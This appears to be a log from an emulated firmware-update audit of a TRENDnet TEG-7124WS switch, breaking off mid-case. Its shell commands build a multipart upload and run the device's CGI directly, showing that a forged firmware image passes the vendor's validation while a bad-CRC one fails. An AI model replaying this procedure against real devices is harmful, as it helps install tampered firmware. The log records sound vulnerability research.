@@ -1,0 +1,563 @@
+[    0.1s] host fixture /forged.imag: 21084224 bytes md5 51c823805ab963195e6d6046653c0e52
+[    0.1s] host fixture /bad.imag: 21084224 bytes md5 b944fe7333a2f8c810efb564d87ce1e4
+[    0.1s] host fixture /v.imag: 20715584 bytes md5 3d6fe9cf83dc4ac696667566fb035be1
+[    0.1s] host HTTP fixture listening on 127.0.0.1:34517 (guest reaches it as 192.168.0.2:34517)
+[    0.1s] kernel=/home/tangzhizhuo/datasets/kernels/mipseb/vmlinux-4.19.0-21-4kc-malta rootfs=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEG-7124WS__B12-27/_work/unpack/rootfs arch=mipseb web_daemon='/bin/uhttpd -p 8000 -h /www -u /api -a b -X d'
+[   32.7s] boot info: {"ok": true, "boot_outcome": "ReachOK", "arch": "mipseb", "boot_s": 32.509, "qemu_boot_s": 9.790397829376161, "host_port": 46469, "port_forwards": {"8000": 46469}, "readiness": {"ready": true, "tcp_listening": true, "http_status": 200, "body_bytes": 4222, "hollow": false, "reason": "web server answered with a non-hollow HTTP response"}, "daemons_failed_count": 0, "shims_failed": []}
+[   32.7s] qemu argv: /usr/bin/qemu-system-mips -M malta -cpu 24Kf -m 512 -nographic -kernel /home/tangzhizhuo/datasets/kernels/mipseb/vmlinux-4.19.0-21-4kc-malta -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEG-7124WS__B12-27/_work/emu/boot_profile.cpio.gz -drive file=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEG-7124WS__B12-27/_work/emu/vmstate.qcow2,format=qcow2,if=ide -append console=ttyS0 rdinit=/init rootfstype=ramfs -nic user,model=pcnet,net=192.168.0.0/24,host=192.168.0.2,hostfwd=tcp:127.0.0.1:46469-192.168.0.1:8000 -serial unix:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEG-7124WS__B12-27/_work/emu/ttyS0.sock,server,nowait -qmp unix:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEG-7124WS__B12-27/_work/emu/qmp.sock,server,nowait -monitor none -no-reboot -pidfile /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEG-7124WS__B12-27/_work/emu/qemu.pid
+[   32.9s] GUEST$ uname -a; netstat -ltn; ps
+    rc=0 out=[    9.254977] urandom_read_iter: 8 callbacks suppressed
+[    9.254994] random: uname: uninitialized urandom read (4 bytes read)
+Linux (none) 4.19.0-21-4kc-malta #1 SMP Debian 4.19.249-2 (2022-06-30) mips GNU/Linux
+Active Internet connections (only servers)
+Proto Recv-Q Send-Q Local Address           Foreign Address         State       
+tcp        0      0 0.0.0.0:8000            0.0.0.0:*               LISTEN      
+tcp        0      0 :::8000                 :::*                    LISTEN      
+PID   USER     TIME   COMMAND
+    1 root       0:03 /bin/sh
+    2 root       0:00 [kthreadd]
+    3 root       0:00 [rcu_gp]
+    4 root       0:00 [rcu_par_gp]
+    5 root       0:00 [kworker/0:0-eve]
+    6 root       0:00 [kworker/0:0H-ev]
+    7 root       0:00 [kworker/u2:0-ev]
+    8 root       0:00 [mm_percpu_wq]
+    9 root       0:00 [ksoftirqd/0]
+   10 root       0:00 [rcu_sched]
+   11 root       0:00 [rcu_bh]
+   12 root       0:00 [migration/0]
+   13 root       0:00 [kworker/0:1-ipv]
+   14 root       0:00 [cpuhp/0]
+   15 root       0:00 [kdevtmpfs]
+   16 root       0:00 [netns]
+   17 root       0:00 [kauditd]
+   18 root       0:00 [khungtaskd]
+   19 root       0:00 [oom_reaper]
+   20 root       0:00 [writeback]
+   21 root       0:00 [kcompactd0]
+   22 root       0:00 [ksmd]
+   23 root       0:00 [crypto]
+   24 root       0:00 [kintegrityd]
+   25 root       0:00 [kblockd]
+   26 root       0:00 [ata_sff]
+   27 root       0:00 [devfreq_wq]
+   28 root       0:00 [watchdogd]
+   29 root       0:00 [kworker/0:1H-ev]
+   30 root       0:00 [kswapd0]
+   45 root       0:00 [kthrotld]
+   46 root       0:00 [ipv6_addrconf]
+   47 root       0:00 [kworker/u2:1]
+   49 root       0:00 [kworker/u2:2-ev]
+   57 root       0:00 [kstrp]
+  106 root       0:00 /ro_verifier/busd --sock /vendor_root/var/cfm_socket --ct
+  128 root       0:00 /bin/ubusd
+  133 root       0:00 /bin/uhttpd -p 8000 -h /www -u /api -a b -X d
+  144 root       0:00 ps
+[   32.9s] GUEST$ ls -la /www/cgi-bin; ls /etc/sophos
+    rc=1 out=total 136
+drwxrwxr-x    2 root     root             0 Jan  1  1970 .
+drwxrwxr-x    5 root     root             0 Jan  1  1970 ..
+-rwxrwxr-x    1 root     root        137660 Jan  1  1970 data.cgi
+ls: /etc/sophos: No such file or directory
+[   33.0s] GUEST$ printf 'SERIES_MAGIC:09600001\nSERIES_NAME:TEG-RTL93xx\nMAGIC_NUMBER:0x60520003\n' > /tmp/Env_Info.txt; cat /tmp/Env_Info.txt
+    rc=0 out=# printf 'SERIES_MAGIC:09600001\nSERIES_NAME:TEG-RTL93xx\nMAGIC_NUMBER:0x6052000
+3\n' > /tmp/Env_Info.txt; cat /tmp/Env_Info.txt
+SERIES_MAGIC:09600001
+SERIES_NAME:TEG-RTL93xx
+MAGIC_NUMBER:0x60520003
+[   33.0s] GUEST$ mkdir -p /tmp/cgi /tmp/app /tmp/upgrade; ls -la /tmp
+    rc=0 out=# mkdir -p /tmp/cgi /tmp/app /tmp/upgrade; ls -la /tmp
+519207_31__=$?
+total 8
+drwxrwxrwt    6 root     root           160 Dec 28 09:55 .
+drwxr-xr-x   17 root     root             0 Jan  1  1970 ..
+-rw-r--r--    1 root     root            17 Dec 28 09:55 .vfy_epoch
+-rw-r--r--    1 root     root            70 Dec 28 09:55 Env_Info.txt
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 app
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 cgi
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 etc
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 upgrade
+[   33.0s] === A. HTTP entry point without credentials (uhttpd JWT gate)
+[   33.0s] HTTP index: GET / -> 4446 bytes in 0.0s
+[   33.0s]     HTTP/1.1 200 OK
+    Connection: close
+    ETag: "1b9c-107e-0"
+    Last-Modified: Thu, 01 Jan 1970 00:00:00 GMT
+    Date: Mon, 28 Dec 2026 09:55:51 GMT
+    Cache-Control: no-cache, no-store
+    Content-Type: text/html
+    Content-Length: 4222
+        <!doctype html><html lang="en"><head><meta charset="utf-8"/><link rel="icon" href="/faviconTrendnet.ico"/><meta name="viewport" content="width=device-width,initial-scale=1"/><meta name="theme-color" content="#000000"/><meta name="description" content="Web site created using create-react-app"/><link rel="manifest" href="/manifest.json"/><title></title><link href="/static/css/2.5537b6e8.chunk.css" rel="stylesheet"><link href="/static/css/main.ac63532b.chunk.css" rel="stylesheet"></head><body><noscript>You need to enable JavaScript to run this app.</noscript><div id="app"><div class="unsupportBrowser" style="opacity:0;position:absolute;top:40%;left:50%;transform:translat
+[   33.0s] HTTP image_upload_noauth: POST /cgi-bin/data.cgi?image_upload -> 133 bytes in 0.0s
+[   33.0s]     HTTP/1.1 401 Unauthorized
+    Connection: close
+    Transfer-Encoding: chunked
+    Content-Type: text/html
+        15
+    <h1>Unauthorized</h1>
+    0
+        
+[   33.0s] HTTP image_check_noauth: POST /cgi-bin/data.cgi?image_check -> 133 bytes in 0.0s
+[   33.0s]     HTTP/1.1 401 Unauthorized
+    Connection: close
+    Transfer-Encoding: chunked
+    Content-Type: text/html
+        15
+    <h1>Unauthorized</h1>
+    0
+        
+[   33.0s] === case forged: reset upgrade state left by the previous case (cgi_upgrade_handle.sh holds for 12 s)
+[   33.0s] GUEST$ cd /
+    rc=0 out=# cd /
+[   47.0s] GUEST$ sleep 14
+    rc=0 out=
+[   47.1s] GUEST$ rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp/cgi/cgic_progress /tmp/Firmware.img
+    rc=0 out=rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp# rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp/cgi/cgic_prog
+ress /tmp/Firmware.img
+[   47.2s] GUEST$ rm -rf /tmp/upgrade; ls -la /tmp
+    rc=0 out=# rm -rf /tmp/upgrade; ls -la /tmp
+total 8
+drwxrwxrwt    5 root     root           140 Dec 28 09:56 .
+drwxr-xr-x   17 root     root             0 Jan  1  1970 ..
+-rw-r--r--    1 root     root            17 Dec 28 09:55 .vfy_epoch
+-rw-r--r--    1 root     root            70 Dec 28 09:55 Env_Info.txt
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 app
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 cgi
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 etc
+[   47.2s] === case forged: fetch /forged.imag into the guest with the vendor curl (plaintext HTTP, no credentials)
+[   50.0s] HOST-HTTP: served /forged.imag (21084224 bytes) to 127.0.0.1
+[   50.6s] GUEST$ /bin/curl -s -o /tmp/forged.imag http://192.168.0.2:34517/forged.imag; echo curl_rc=$?
+    rc=0 out=# /bin/curl -s -o /tmp/forged.imag http://192.168.0.2:34517/forged.imag; echo cu
+rl_rc=$?
+[   25.188810] random: crng init done
+[   25.188994] random: 12 urandom warning(s) missed due to ratelimiting
+curl_rc=0
+[   52.0s] GUEST$ ls -la /tmp/forged.imag; md5sum /tmp/forged.imag
+    rc=0 out=ls -la /tmp/forged.imag; md5sum /tmp/forged.imag
+echo __RC_35192# ls -la /tmp/forged.imag; md5sum /tmp/forged.imag
+07_37__=$?
+-rw-r--r--    1 root     root      21084224 Dec 28 09:56 /tmp/forged.imag
+51c823805ab963195e6d6046653c0e52  /tmp/forged.imag
+[   52.0s] GUEST$ printf -- '--B1227POC\r\nContent-Disposition: form-data; name="file"; filename="forged.imag"\r\nContent-Type: application/octet-stream\r\n\r\n' > /tmp/body.bin
+    rc=0 out=# printf -- '--B1227POC\r\nContent-Disposition: form-data; name="file"; filename
+="forged.imag"\r\nContent-Type: application/octet-stream\r\n\r\n' > /tmp/body.bi
+n
+[   52.2s] GUEST$ cat /tmp/forged.imag >> /tmp/body.bin
+    rc=0 out=
+[   52.2s] GUEST$ printf -- '\r\n--B1227POC--\r\n' >> /tmp/body.bin
+    rc=0 out=# printf -- '\r\n--B1227POC--\r\n' >> /tmp/body.bin
+[   52.3s] GUEST$ echo 'export QUERY_STRING=image_upload' > /tmp/run.sh
+    rc=0 out=
+[   52.3s] GUEST$ echo 'export REQUEST_METHOD=POST' >> /tmp/run.sh
+    rc=0 out=
+[   52.3s] GUEST$ echo "export CONTENT_TYPE='multipart/form-data; boundary=B1227POC'" >> /tmp/run.sh
+    rc=0 out=# echo "export CONTENT_TYPE='multipart/form-data; boundary=B1227POC'" >> /tmp/ru
+n.sh
+[   52.3s] GUEST$ echo 'export CONTENT_LENGTH=$(stat -c %s /tmp/body.bin)' >> /tmp/run.sh
+    rc=0 out=
+[   52.4s] GUEST$ echo '/www/cgi-bin/data.cgi < /tmp/body.bin > /tmp/out.txt 2> /tmp/err.txt' >> /tmp/run.sh
+    rc=0 out=# echo '/www/cgi-bin/data.cgi < /tmp/body.bin > /tmp/out.txt 2> /tmp/err.txt' >>
+ /tmp/run.sh
+[   52.4s] GUEST$ echo 'echo cgi_rc=$?; cat /tmp/out.txt; echo; cat /tmp/err.txt' >> /tmp/run.sh
+    rc=0 out=
+[  139.9s] GUEST$ sh /tmp/run.sh
+    rc=0 out=cgi_rc=0
+Content-type: application/json
+
+{"cgi_res":{"file_name" : "forged.imag","file_size" : 21084224,"errCode": 0,"message":""}}
+[  139.9s] GUEST$ cat /tmp/out.txt; echo; stat -c %s /tmp/out.txt /tmp/err.txt
+    rc=0 out=cat /tmp/out.txt; echo; stat -c %s /tmp/out.txt /tmp/err.txt
+ech# cat /tmp/out.txt; echo; stat -c %s /tmp/out.txt /tmp/err.txt
+Content-type: application/json
+
+{"cgi_res":{"file_name" : "forged.imag","file_size" : 21084224,"errCode": 0,"message":""}}
+124
+0
+[  140.3s] GUEST$ ls -la /tmp/Firmware.img; md5sum /tmp/Firmware.img
+    rc=0 out=# ls -la /tmp/Firmware.img; md5sum /tmp/Firmware.img
+-rw-r--r--    1 root     root      21084224 Dec 28 09:57 /tmp/Firmware.img
+9207_49__=$?
+51c823805ab963195e6d6046653c0e52  /tmp/Firmware.img
+[  140.3s] === case forged: data.cgi image_check (the device's own validation chain)
+[  140.3s] GUEST$ echo 'export QUERY_STRING=image_check' > /tmp/run2.sh
+    rc=0 out=# echo 'export QUERY_STRING=image_check' > /tmp/run2.sh
+[  140.3s] GUEST$ echo 'export REQUEST_METHOD=POST' >> /tmp/run2.sh
+    rc=0 out=
+[  140.4s] GUEST$ echo 'export CONTENT_TYPE=application/x-www-form-urlencoded' >> /tmp/run2.sh
+    rc=0 out=
+[  140.4s] GUEST$ echo 'export CONTENT_LENGTH=0' >> /tmp/run2.sh
+    rc=0 out=
+[  140.4s] GUEST$ echo '/www/cgi-bin/data.cgi < /dev/null > /tmp/out2.txt 2> /tmp/err2.txt' >> /tmp/run2.sh
+    rc=0 out=# echo '/www/cgi-bin/data.cgi < /dev/null > /tmp/out2.txt 2> /tmp/err2.txt' >> /
+tmp/run2.sh
+[  140.5s] GUEST$ echo 'echo cgi_rc=$?; cat /tmp/out2.txt; echo; cat /tmp/err2.txt' >> /tmp/run2.sh
+    rc=0 out=# echo 'echo cgi_rc=$?; cat /tmp/out2.txt; echo; cat /tmp/err2.txt' >> /tmp/run2
+.sh
+[  144.8s] GUEST$ sh /tmp/run2.sh
+    rc=0 out=cgi_rc=0
+Content-type: application/json
+
+{"cgi_res":{"errCode": 0,"message":"1.00.02"}}
+[  144.9s] GUEST$ cat /tmp/out2.txt; echo; stat -c %s /tmp/out2.txt /tmp/err2.txt
+    rc=0 out=# cat /tmp/out2.txt; echo; stat -c %s /tmp/out2.txt /tmp/err2.txt
+Content-type: application/json
+
+{"cgi_res":{"errCode": 0,"message":"1.00.02"}}
+80
+0
+[  144.9s] GUEST$ ls -la /tmp/Firmware_holding.txt /tmp/cgi/cgic_progress
+    rc=0 out=# ls -la /tmp/Firmware_holding.txt /tmp/cgi/cgic_progress
+C_3519207_58__=$?
+-rw-r--r--    1 root     root             0 Dec 28 09:57 /tmp/Firmware_holding.txt
+-rw-r--r--    1 root     root             2 Dec 28 09:57 /tmp/cgi/cgic_progress
+[  144.9s] GUEST$ ls -la /tmp/upgrade /tmp/upgrade/image
+    rc=0 out=# ls -la /tmp/upgrade /tmp/upgrade/image
+
+/tmp/upgrade:
+total 4
+drwxr-xr-x    3 root     root            80 Dec 28 09:57 .
+drwxrwxrwt    6 root     root           340 Dec 28 09:57 ..
+-rw-------    1 root     root           136 Dec 28 09:57 file_info.txt
+drwxr-xr-x    2 root     root           200 Dec 28 09:57 image
+
+/tmp/upgrade/image:
+total 20596
+drwxr-xr-x    2 root     root           200 Dec 28 09:57 .
+drwxr-xr-x    3 root     root            80 Dec 28 09:57 ..
+-rwxrwxr-x    1 1000     1000            43 Aug 31  2022 firmware_information.txt
+-rw-r--r--    1 root     root           151 Dec 28 09:57 image.txt
+-rwxrwxr-x    1 1000     1000           270 Aug 31  2022 iss_imagecheck.sh
+-rwxrwxr-x    1 1000     1000          3083 Aug 31  2022 iss_imageupgrade.sh
+-rwxrwxr-x    1 1000     1000          3025 Aug 31  2022 iss_nand_imageupgrade.sh
+-rwxrwxr-x    1 1000     1000          4162 Aug 31  2022 iss_nand_imageupgrade_with_rescue.sh
+-rw-rw-r--    1 1000     1000      21056663 Aug 31  2022 series_vmlinux.bix
+-rwxrwxr-x    1 1000     1000           253 Aug 31  2022 supportlist.txt
+[  145.0s] GUEST$ cat /tmp/upgrade/file_info.txt
+    rc=0 out=cat /tmp/upgrade/file_info.txt
+# cat /tmp/upgrade/file_info.txt
+Filename: Firmware.img
+magic number: 0x09600001
+date: 2022/8/31 06:24
+size: 21084160
+Vendor: senao
+version: 1.00.02
+module: IMG-1.00.02
+[  145.0s] GUEST$ cat /tmp/upgrade/image/image.txt
+    rc=0 out=# cat /tmp/upgrade/image/image.txt
+magic number: 0x93000000
+header crc: 0xc1bfc735
+date: 2022/8/31 14:24
+filesize: 21056599
+Data crc: 0xcd930f79
+Module: IMG-1.00.02 
+Model: 
+CheckFlag:1
+[  145.3s] GUEST$ md5sum /tmp/upgrade/image/series_vmlinux.bix
+    rc=0 out=# md5sum /tmp/upgrade/image/series_vmlinux.bix
+2__=$?
+15a1d3736c010fb2c67f4056cbce2588  /tmp/upgrade/image/series_vmlinux.bix
+[  145.4s] GUEST$ cd /tmp/upgrade/image; ./iss_imagecheck.sh 0x60520003
+    rc=0 out=# cd /tmp/upgrade/image; ./iss_imagecheck.sh 0x60520003
+3519207_63__=$?
+0
+[  145.4s] GUEST$ ls /etc/sophos
+    rc=1 out=# ls /etc/sophos
+ls: /etc/sophos: No such file or directory
+[  145.4s] GUEST$ cat /tmp/Env_Info.txt
+    rc=0 out=# cat /tmp/Env_Info.txt
+SERIES_MAGIC:09600001
+SERIES_NAME:TEG-RTL93xx
+MAGIC_NUMBER:0x60520003
+[  145.4s] === case forged_bad_crc: reset upgrade state left by the previous case (cgi_upgrade_handle.sh holds for 12 s)
+[  145.4s] GUEST$ cd /
+    rc=0 out=
+[  159.5s] GUEST$ sleep 14
+    rc=0 out=
+[  159.9s] GUEST$ rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp/cgi/cgic_progress /tmp/Firmware.img
+    rc=0 out=rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp# rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp/cgi/cgic_prog
+ress /tmp/Firmware.img
+[  160.0s] GUEST$ rm -rf /tmp/upgrade; ls -la /tmp
+    rc=0 out=# rm -rf /tmp/upgrade; ls -la /tmp
+total 41208
+drwxrwxrwt    5 root     root           300 Dec 28 09:57 .
+drwxr-xr-x   17 root     root             0 Jan  1  1970 ..
+-rw-r--r--    1 root     root            17 Dec 28 09:55 .vfy_epoch
+-rw-r--r--    1 root     root            70 Dec 28 09:55 Env_Info.txt
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 app
+-rw-r--r--    1 root     root      21084363 Dec 28 09:56 body.bin
+drwxr-xr-x    2 root     root            40 Dec 28 09:57 cgi
+-rw-r--r--    1 root     root             0 Dec 28 09:56 err.txt
+-rw-r--r--    1 root     root             0 Dec 28 09:57 err2.txt
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 etc
+-rw-r--r--    1 root     root      21084224 Dec 28 09:56 forged.imag
+-rw-r--r--    1 root     root           124 Dec 28 09:57 out.txt
+-rw-r--r--    1 root     root            80 Dec 28 09:57 out2.txt
+-rw-r--r--    1 root     root           297 Dec 28 09:56 run.sh
+-rw-r--r--    1 root     root           263 Dec 28 09:57 run2.sh
+[  160.0s] === case forged_bad_crc: fetch /bad.imag into the guest with the vendor curl (plaintext HTTP, no credentials)
+[  162.9s] HOST-HTTP: served /bad.imag (21084224 bytes) to 127.0.0.1
+[  162.9s] GUEST$ /bin/curl -s -o /tmp/bad.imag http://192.168.0.2:34517/bad.imag; echo curl_rc=$?
+    rc=0 out=# /bin/curl -s -o /tmp/bad.imag http://192.168.0.2:34517/bad.imag; echo curl_rc=
+$?
+curl_rc=0
+[  164.0s] GUEST$ ls -la /tmp/bad.imag; md5sum /tmp/bad.imag
+    rc=0 out=# ls -la /tmp/bad.imag; md5sum /tmp/bad.imag
+-rw-r--r--    1 root     root      21084224 Dec 28 09:58 /tmp/bad.imag_=$?
+
+b944fe7333a2f8c810efb564d87ce1e4  /tmp/bad.imag
+[  164.1s] GUEST$ printf -- '--B1227POC\r\nContent-Disposition: form-data; name="file"; filename="bad.imag"\r\nContent-Type: application/octet-stream\r\n\r\n' > /tmp/body.bin
+    rc=0 out=# printf -- '--B1227POC\r\nContent-Disposition: form-data; name="file"; filename
+="bad.imag"\r\nContent-Type: application/octet-stream\r\n\r\n' > /tmp/body.bin
+[  164.2s] GUEST$ cat /tmp/bad.imag >> /tmp/body.bin
+    rc=0 out=# cat /tmp/bad.imag >> /tmp/body.bin
+[  164.2s] GUEST$ printf -- '\r\n--B1227POC--\r\n' >> /tmp/body.bin
+    rc=0 out=# printf -- '\r\n--B1227POC--\r\n' >> /tmp/body.bin
+[  164.2s] GUEST$ echo 'export QUERY_STRING=image_upload' > /tmp/run.sh
+    rc=0 out=
+[  164.3s] GUEST$ echo 'export REQUEST_METHOD=POST' >> /tmp/run.sh
+    rc=0 out=
+[  164.3s] GUEST$ echo "export CONTENT_TYPE='multipart/form-data; boundary=B1227POC'" >> /tmp/run.sh
+    rc=0 out=# echo "export CONTENT_TYPE='multipart/form-data; boundary=B1227POC'" >> /tmp/ru
+n.sh
+[  164.3s] GUEST$ echo 'export CONTENT_LENGTH=$(stat -c %s /tmp/body.bin)' >> /tmp/run.sh
+    rc=0 out=
+[  164.4s] GUEST$ echo '/www/cgi-bin/data.cgi < /tmp/body.bin > /tmp/out.txt 2> /tmp/err.txt' >> /tmp/run.sh
+    rc=0 out=# echo '/www/cgi-bin/data.cgi < /tmp/body.bin > /tmp/out.txt 2> /tmp/err.txt' >>
+ /tmp/run.sh
+[  164.4s] GUEST$ echo 'echo cgi_rc=$?; cat /tmp/out.txt; echo; cat /tmp/err.txt' >> /tmp/run.sh
+    rc=0 out=
+[  250.3s] GUEST$ sh /tmp/run.sh
+    rc=0 out=cgi_rc=0
+Content-type: application/json
+
+{"cgi_res":{"file_name" : "bad.imag","file_size" : 21084224,"errCode": 0,"message":""}}
+[  250.4s] GUEST$ cat /tmp/out.txt; echo; stat -c %s /tmp/out.txt /tmp/err.txt
+    rc=0 out=cat /tmp/out.txt; echo; stat -c %s /tmp/out.txt /tmp/err.txt
+ech# cat /tmp/out.txt; echo; stat -c %s /tmp/out.txt /tmp/err.txt
+Content-type: application/json
+
+{"cgi_res":{"file_name" : "bad.imag","file_size" : 21084224,"errCode": 0,"message":""}}
+121
+0
+[  250.7s] GUEST$ ls -la /tmp/Firmware.img; md5sum /tmp/Firmware.img
+    rc=0 out=9207_83__=$?
+-rw-r--r--    1 root     root      21084224 Dec 28 09:59 /tmp/Firmware.img
+b944fe7333a2f8c810efb564d87ce1e4  /tmp/Firmware.img
+[  250.7s] === case forged_bad_crc: data.cgi image_check (the device's own validation chain)
+[  250.8s] GUEST$ echo 'export QUERY_STRING=image_check' > /tmp/run2.sh
+    rc=0 out=# echo 'export QUERY_STRING=image_check' > /tmp/run2.sh
+[  250.8s] GUEST$ echo 'export REQUEST_METHOD=POST' >> /tmp/run2.sh
+    rc=0 out=
+[  250.8s] GUEST$ echo 'export CONTENT_TYPE=application/x-www-form-urlencoded' >> /tmp/run2.sh
+    rc=0 out=
+[  250.8s] GUEST$ echo 'export CONTENT_LENGTH=0' >> /tmp/run2.sh
+    rc=0 out=
+[  250.9s] GUEST$ echo '/www/cgi-bin/data.cgi < /dev/null > /tmp/out2.txt 2> /tmp/err2.txt' >> /tmp/run2.sh
+    rc=0 out=# echo '/www/cgi-bin/data.cgi < /dev/null > /tmp/out2.txt 2> /tmp/err2.txt' >> /
+tmp/run2.sh
+[  250.9s] GUEST$ echo 'echo cgi_rc=$?; cat /tmp/out2.txt; echo; cat /tmp/err2.txt' >> /tmp/run2.sh
+    rc=0 out=# echo 'echo cgi_rc=$?; cat /tmp/out2.txt; echo; cat /tmp/err2.txt' >> /tmp/run2
+.sh
+[  254.3s] GUEST$ sh /tmp/run2.sh
+    rc=0 out=cgi_rc=0
+Content-type: application/json
+
+{"cgi_res":{"errCode": 4,"message":""}}
+[  254.4s] GUEST$ cat /tmp/out2.txt; echo; stat -c %s /tmp/out2.txt /tmp/err2.txt
+    rc=0 out=# cat /tmp/out2.txt; echo; stat -c %s /tmp/out2.txt /tmp/err2.txt
+Content-type: application/json
+
+{"cgi_res":{"errCode": 4,"message":""}}
+73
+0
+[  254.4s] GUEST$ ls -la /tmp/Firmware_holding.txt /tmp/cgi/cgic_progress
+    rc=1 out=# ls -la /tmp/Firmware_holding.txt /tmp/cgi/cgic_progress
+C_3519207_92__=$?
+ls: /tmp/Firmware_holding.txt: No such file or directory
+-rw-r--r--    1 root     root             4 Dec 28 09:59 /tmp/cgi/cgic_progress
+[  254.4s] GUEST$ ls -la /tmp/upgrade /tmp/upgrade/image
+    rc=1 out=ls: /tmp/upgrade: No such file or directory
+ls: /tmp/upgrade/image: No such file or directory
+[  254.5s] GUEST$ cat /tmp/upgrade/file_info.txt
+    rc=1 out=cat: can't open '/tmp/upgrade/file_info.txt': No such file or directory
+[  254.5s] GUEST$ cat /tmp/upgrade/image/image.txt
+    rc=1 out=# cat /tmp/upgrade/image/image.txt
+cat: can't open '/tmp/upgrade/image/image.txt': No such file or directory
+[  254.5s] GUEST$ md5sum /tmp/upgrade/image/series_vmlinux.bix
+    rc=1 out=6__=$?
+md5sum: can't open '/tmp/upgrade/image/series_vmlinux.bix': No such file or directory
+[  254.5s] GUEST$ cd /tmp/upgrade/image; ./iss_imagecheck.sh 0x60520003
+    rc=127 out=/bin/sh: cd: can't cd to /tmp/upgrade/image
+/bin/sh: ./iss_imagecheck.sh: not found
+[  254.6s] GUEST$ ls /etc/sophos
+    rc=1 out=ls: /etc/sophos: No such file or directory
+[  254.6s] GUEST$ cat /tmp/Env_Info.txt
+    rc=0 out=# cat /tmp/Env_Info.txt
+SERIES_MAGIC:09600001
+SERIES_NAME:TEG-RTL93xx
+MAGIC_NUMBER:0x60520003
+[  254.6s] === case genuine: reset upgrade state left by the previous case (cgi_upgrade_handle.sh holds for 12 s)
+[  254.6s] GUEST$ cd /
+    rc=0 out=# cd /
+[  268.6s] GUEST$ sleep 14
+    rc=0 out=
+[  268.7s] GUEST$ rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp/cgi/cgic_progress /tmp/Firmware.img
+    rc=0 out=rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp# rm -f /tmp/Firmware_holding.txt /tmp/Firmware_uploading.txt /tmp/cgi/cgic_prog
+ress /tmp/Firmware.img
+[  268.7s] GUEST$ rm -rf /tmp/upgrade; ls -la /tmp
+    rc=0 out=# rm -rf /tmp/upgrade; ls -la /tmp
+total 61800
+drwxrwxrwt    5 root     root           320 Dec 28 09:59 .
+drwxr-xr-x   17 root     root             0 Jan  1  1970 ..
+-rw-r--r--    1 root     root            17 Dec 28 09:55 .vfy_epoch
+-rw-r--r--    1 root     root            70 Dec 28 09:55 Env_Info.txt
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 app
+-rw-r--r--    1 root     root      21084224 Dec 28 09:58 bad.imag
+-rw-r--r--    1 root     root      21084360 Dec 28 09:58 body.bin
+drwxr-xr-x    2 root     root            40 Dec 28 09:59 cgi
+-rw-r--r--    1 root     root             0 Dec 28 09:58 err.txt
+-rw-r--r--    1 root     root             0 Dec 28 09:59 err2.txt
+drwxr-xr-x    2 root     root            40 Dec 28 09:55 etc
+-rw-r--r--    1 root     root      21084224 Dec 28 09:56 forged.imag
+-rw-r--r--    1 root     root           121 Dec 28 09:59 out.txt
+-rw-r--r--    1 root     root            73 Dec 28 09:59 out2.txt
+-rw-r--r--    1 root     root           297 Dec 28 09:58 run.sh
+-rw-r--r--    1 root     root           263 Dec 28 09:59 run2.sh
+[  268.7s] === case genuine: fetch /v.imag into the guest with the vendor curl (plaintext HTTP, no credentials)
+[  271.8s] HOST-HTTP: served /v.imag (20715584 bytes) to 127.0.0.1
+[  271.8s] GUEST$ /bin/curl -s -o /tmp/v.imag http://192.168.0.2:34517/v.imag; echo curl_rc=$?
+    rc=0 out=# /bin/curl -s -o /tmp/v.imag http://192.168.0.2:34517/v.imag; echo curl_rc=$?
+curl_rc=0
+[  272.1s] GUEST$ ls -la /tmp/v.imag; md5sum /tmp/v.imag
+    rc=0 out=# ls -la /tmp/v.imag; md5sum /tmp/v.imag
+-rw-r--r--    1 root     root      20715584 Dec 28 09:59 /tmp/v.imag
+?
+3d6fe9cf83dc4ac696667566fb035be1  /tmp/v.imag
+[  272.2s] GUEST$ printf -- '--B1227POC\r\nContent-Disposition: form-data; name="file"; filename="v.imag"\r\nContent-Type: application/octet-stream\r\n\r\n' > /tmp/body.bin
+    rc=0 out=# printf -- '--B1227POC\r\nContent-Disposition: form-data; name="file"; filename
+="v.imag"\r\nContent-Type: application/octet-stream\r\n\r\n' > /tmp/body.bin
+[  272.3s] GUEST$ cat /tmp/v.imag >> /tmp/body.bin
+    rc=0 out=# cat /tmp/v.imag >> /tmp/body.bin
+[  272.3s] GUEST$ printf -- '\r\n--B1227POC--\r\n' >> /tmp/body.bin
+    rc=0 out=# printf -- '\r\n--B1227POC--\r\n' >> /tmp/body.bin
+[  272.4s] GUEST$ echo 'export QUERY_STRING=image_upload' > /tmp/run.sh
+    rc=0 out=
+[  272.4s] GUEST$ echo 'export REQUEST_METHOD=POST' >> /tmp/run.sh
+    rc=0 out=
+[  272.4s] GUEST$ echo "export CONTENT_TYPE='multipart/form-data; boundary=B1227POC'" >> /tmp/run.sh
+    rc=0 out=# echo "export CONTENT_TYPE='multipart/form-data; boundary=B1227POC'" >> /tmp/ru
+n.sh
+[  272.5s] GUEST$ echo 'export CONTENT_LENGTH=$(stat -c %s /tmp/body.bin)' >> /tmp/run.sh
+    rc=0 out=
+[  272.5s] GUEST$ echo '/www/cgi-bin/data.cgi < /tmp/body.bin > /tmp/out.txt 2> /tmp/err.txt' >> /tmp/run.sh
